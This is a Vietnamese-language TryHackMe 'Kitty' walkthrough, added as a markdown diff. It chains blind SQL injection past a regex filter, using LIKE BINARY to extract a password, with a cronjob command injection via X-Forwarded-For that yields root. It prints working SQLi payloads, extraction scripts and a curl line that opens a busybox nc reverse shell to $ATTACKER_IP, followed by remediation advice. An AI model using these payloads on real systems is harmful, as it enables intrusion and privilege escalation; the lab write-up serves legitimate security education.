@@ -1,0 +1,220 @@
+---
+title: 'Kitty'
+description: 'Blind SQL injection với từ khóa BINARY vượt bộ lọc để trích xuất thông tin đăng nhập SSH, sau đó command injection qua cronjob thông qua header X-Forwarded-For không được kiểm tra để leo thang lên root.'
+date: 2026-11-20
+platform: tryhackme
+room: 'Kitty'
+roomUrl: 'https://tryhackme.com/room/kitty'
+difficulty: medium
+tags:
+  - 'web'
+  - 'sql-injection'
+  - 'linux'
+  - 'privesc'
+  - 'command-injection'
+  - 'ssh'
+vulnClasses:
+  - 'blind sql injection'
+  - 'cronjob command injection'
+  - 'insecure command execution'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "Kitty" trên TryHackMe. Bộ lọc SQL injection của form đăng nhập chặn các payload phổ biến nhưng lại để lọt UNION SELECT — chúng ta trích xuất mật khẩu admin từng ký tự một bằng phương pháp blind Boolean với từ khóa BINARY của MySQL để phân biệt chữ hoa/thường. Truy cập SSH dẫn đến một cronjob truyền giá trị header X-Forwarded-For chưa được làm sạch vào lệnh shell, cho phép command injection với quyền root._
+
+> Kitty là một thử thách huấn luyện được ủy quyền trên TryHackMe; mọi thứ ở đây được thực hiện trên mục tiêu thực hành hợp pháp. Flag và thông tin đăng nhập đã được ẩn đi. Các giá trị hiển thị dạng `<redacted>` là giá trị thật trên máy nhưng được giấu ở đây.
+
+### TL;DR — toàn bộ chuỗi tấn công
+
+<Callout type="tldr">
+
+Form đăng nhập trên cổng 80 sử dụng bộ lọc SQL injection dựa trên regex, nhưng chỉ chặn một số mẫu (`sleep`, `0x`, `or`, v.v.) — `UNION SELECT` với comment `-- -` đi qua dễ dàng. Form dính lỗi **blind Boolean SQL injection**: injection thành công cho đăng nhập, thất bại thì không, lộ một bit mỗi request. Chúng ta liệt kê database (`mywebsite`), bảng (`siteusers`), user (`kitty`), và mật khẩu. Toán tử `LIKE` của MySQL mặc định không phân biệt hoa/thường — thêm từ khóa **`BINARY`** ép so sánh từng byte và trích xuất đúng mật khẩu hỗn hợp hoa/thường → SSH vào `kitty` → user flag.
+
+Một cronjob ẩn chạy `/opt/log_checker.sh` với quyền root mỗi phút. Script đọc các dòng từ `/var/www/development/logged` và echo từng dòng vào `/root/logged` **qua** **`sh -c`** — không hề làm sạch. Trang dev trên `127.0.0.1:8080` ghi **header** **`X-Forwarded-For`** nguyên vẹn vào file log khi phát hiện request "độc hại". Chúng ta tạo request cURL với payload `$()` command-substitution trong header → cronjob thực thi với quyền root → reverse shell → root flag.
+
+</Callout>
+
+### Mục tiêu
+
+```bash
+export IP=<target-ip>
+```
+
+Nmap cho thấy hai dịch vụ:
+
+```text
+22/tcp   SSH      OpenSSH 8.2p1 Ubuntu
+80/tcp   HTTP     Apache 2.4.41 — Trang đăng nhập PHP (PHPSESSID cookie)
+```
+
+Ứng dụng web là một form đăng nhập PHP đơn giản với chức năng đăng ký. Không có trang nào khác ngoài login, register và trang "Welcome" sau khi xác thực.
+
+### Lỗ hổng: bộ lọc SQL injection nửa vời
+
+<Callout type="insight">
+
+Code PHP của form đăng nhập chạy các giá trị được gửi qua một danh sách chặn regex trước khi truyền chúng **không được làm sạch** vào truy vấn SQL thô:
+
+```php
+$evilwords = ["/sleep/i", "/0x/i", "/\\*\\*/", "/-- [a-z0-9]{4}/i", "/ifnull/i", "/ or /i"];
+```
+
+Bộ lọc bắt một số chữ ký của SQLMap và từ khóa `or`, nhưng bỏ sót `UNION`, `SELECT`, `LIKE`, `FROM`, dấu ngoặc đơn, và các chuỗi comment như `-- -`. Bản thân truy vấn sử dụng nối chuỗi trực tiếp không có prepared statement:
+
+```php
+$sql = "select * from siteusers where username = '$username' and password = '$password';";
+```
+
+Sự kết hợp này — danh sách chặn hẹp cộng với nối chuỗi trực tiếp — cho chúng ta toàn quyền SQL injection chỉ với điều chỉnh cú pháp nhỏ.
+
+</Callout>
+
+### Bước 1 — xác nhận injection và đếm số cột
+
+Gửi `' OR 1=1 -- -` kích hoạt bộ lọc (regex nhận diện `or`). Nhưng `UNION SELECT` với đúng số cột lại cho đăng nhập thành công:
+
+```text
+Username: ' UNION SELECT 1,2,3,4; -- -
+Password: anything
+```
+
+Đăng nhập thành công xác nhận bảng `siteusers` có bốn cột và injection của chúng ta hoạt động.
+
+### Bước 2 — trích xuất blind Boolean: database, bảng, user
+
+Vì injection thành công chuyển hướng đến trang welcome (kích thước response 618 bytes) và thất bại thì ở lại trang login, chúng ta có một Boolean oracle đáng tin cậy. Script Python tự động trích xuất từng ký tự sử dụng `LIKE` với wildcard:
+
+```python
+# Tên database
+query = "' UNION SELECT 1,2,3,4 where database() like '{result}%';-- -"
+# -> mywebsite
+
+# Tên bảng
+query = "' UNION SELECT 1,2,3,4 FROM information_schema.tables WHERE table_schema = 'mywebsite' and table_name like '{result}%';-- -"
+# -> siteusers
+
+# Tên user (loại trừ tài khoản test)
+query = "' UNION SELECT 1,2,3,4 from siteusers where username like '{result}%' and username != 'test'-- -"
+# -> kitty
+```
+
+### Bước 3 — trích xuất mật khẩu với BINARY để phân biệt hoa/thường
+
+Lần trích xuất đầu tiên dùng `LIKE` trả về toàn chữ thường — SSH từ chối. `LIKE` của MySQL mặc định **không phân biệt hoa/thường** với các cột chuỗi không phải binary.
+
+<Callout type="insight">
+
+Thêm từ khóa **`BINARY`** trước giá trị so sánh buộc MySQL so sánh từng byte thay vì từng ký tự, làm cho phép so sánh phân biệt hoa/thường:
+
+```sql
+password LIKE BINARY 'L%'   -- khớp 'L', loại 'l'
+```
+
+Đây là kỹ thuật quan trọng cho blind SQL injection trên MySQL khi giá trị cần trích xuất chứa cả chữ hoa và chữ thường.
+
+</Callout>
+
+```python
+query = "' UNION SELECT 1,2,3,4 from siteusers where username = 'kitty' and password like BINARY '{result}%' -- -"
+# -> <redacted>
+```
+
+SSH giờ hoạt động:
+
+```bash
+ssh kitty@$IP
+# Password: <redacted>
+cat ~/user.txt
+# THM{<redacted>}
+```
+
+### Bước 4 — phát hiện cronjob và đường ống log
+
+Liệt kê cơ bản (sudo -l, SUID, capabilities) không tìm thấy gì. Chạy `pspy64` phát hiện một cronjob thực thi `/opt/log_checker.sh` với quyền root mỗi phút:
+
+```bash
+cat /opt/log_checker.sh
+```
+
+```bash
+#!/bin/sh
+while read ip;
+do
+  /usr/bin/sh -c "echo $ip >> /root/logged";
+done < /var/www/development/logged
+cat /dev/null > /var/www/development/logged
+```
+
+Script đọc từng dòng từ `/var/www/development/logged` và truyền vào `sh -c` qua nối chuỗi — **bất kỳ thứ gì trong file đó đều được thực thi như mã shell bởi root**.
+
+### Bước 5 — truy vết cách dữ liệu đi vào file log
+
+Trang dev tại `127.0.0.1:8080` (tìm qua `apache2ctl -S`) phục vụ cùng ứng dụng PHP từ `/var/www/development/`. Khi bộ lọc SQL injection kích hoạt, nó ghi header `X-Forwarded-For` vào file log:
+
+```php
+$ip = $_SERVER['HTTP_X_FORWARDED_FOR'];
+file_put_contents("/var/www/development/logged", $ip);
+```
+
+Giá trị header **không bao giờ được kiểm tra hay làm sạch** — bất kỳ thứ gì chúng ta gửi đều được ghi vào file, sau đó được cronjob thực thi.
+
+### Bước 6 — command injection qua X-Forwarded-For → root shell
+
+Chúng ta tạo request cURL đến trang dev từ trong phiên SSH. Header `X-Forwarded-For` mang payload `$()` command-substitution. Ký tự `$` được escape để ghi nguyên văn vào file log, không bị shell hiện tại mở rộng:
+
+```bash
+curl -X POST \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  -H "X-Forwarded-For: \$(busybox nc $ATTACKER_IP 4445 -e /bin/bash)" \
+  -d "username=0xb0b&password=test" \
+  http://127.0.0.1:8080/index.php
+```
+
+Trên máy tấn công:
+
+```bash
+nc -lvnp 4445
+```
+
+Khi cronjob chạy, `sh -c "echo $(busybox nc ...)"` thực thi payload với quyền root:
+
+```text
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP] 41958
+id
+uid=0(root) gid=0(root) groups=0(root)
+cat /root/root.txt
+THM{<redacted>}
+```
+
+### Tác động
+
+<Callout type="critical">
+
+**Cao — CVSS 3.1 8.8** (`AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H`). Hai lỗ hổng kết hợp leo thang từ người truy cập web ẩn danh lên root:
+
+- **Blind SQL injection** — trích xuất toàn bộ database bao gồm thông tin đăng nhập, vượt bộ lọc regex yếu chỉ với thay đổi cú pháp nhỏ.
+- **Command injection qua cronjob** — dữ liệu log không được làm sạch được xử lý bởi shell script chạy quyền root cho phép thực thi mã tùy ý.
+- Bước SSH trung gian yêu cầu thông tin đăng nhập đã trích xuất (do đó PR:L), nhưng bản thân thông tin đăng nhập được lấy mà không cần xác thực.
+
+</Callout>
+
+### Khuyến nghị khắc phục
+
+<Callout type="fix">
+
+1. **Sử dụng prepared statement.** Thay thế nối chuỗi bằng truy vấn tham số hóa (`mysqli_prepare` / PDO). Không có lượng regex lọc nào thay thế được cho SQL tham số hóa.
+2. **Không bao giờ truyền dữ liệu không tin cậy vào** **`sh -c`\*\***.\*\* Log checker nên ghi trực tiếp bằng shell redirection hoặc dùng `printf '%s\n'` với giá trị là tham số, không nội suy vào chuỗi lệnh.
+3. **Không tin tưởng** **`X-Forwarded-For`\*\***.\*\* Đây là header do client kiểm soát. Nếu cần ghi log, hãy làm sạch về định dạng IP hợp lệ trước khi ghi.
+4. **Hash mật khẩu.** Database lưu thông tin đăng nhập dưới dạng mà SSH chấp nhận trực tiếp — bcrypt hoặc argon2 sẽ buộc thêm một bước crack nữa.
+
+</Callout>
+
+### Rút ra
+
+- **Bộ lọc SQL injection dựa trên regex luôn có thể bị vượt.** Có quá nhiều phương ngữ SQL, encoding và kiểu comment để chặn hết. Prepared statement là biện pháp phòng thủ duy nhất thực sự.
+- **`BINARY`** **là mẹo blind SQLi cho mật khẩu MySQL hỗn hợp hoa/thường.** So sánh `LIKE` mặc định không phân biệt hoa/thường — thêm `BINARY` buộc khớp byte chính xác và khôi phục giá trị thật.
+- **Cronjob xử lý file bị ảnh hưởng bởi user là mỏ vàng leo thang đặc quyền.** Bất kỳ script nào đọc dữ liệu bên ngoài và truyền vào lệnh shell mà không làm sạch đều là vector command injection — đặc biệt khi chạy với quyền root.
+- **Phòng thủ nhiều lớp sẽ chặn chuỗi này tại nhiều điểm.** Prepared statement chặn SQLi. Kiểm tra đầu vào `X-Forwarded-For` chặn injection. Dùng `printf` thay vì `echo $ip` trong cronjob chặn thực thi. Bất kỳ bản vá nào cũng phá vỡ chuỗi.
+
+Một ví dụ rõ ràng về hai lớp lỗ hổng khác nhau — injection và command injection — kết nối qua cơ chế logging để biến lỗi web thành chiếm quyền toàn hệ thống.
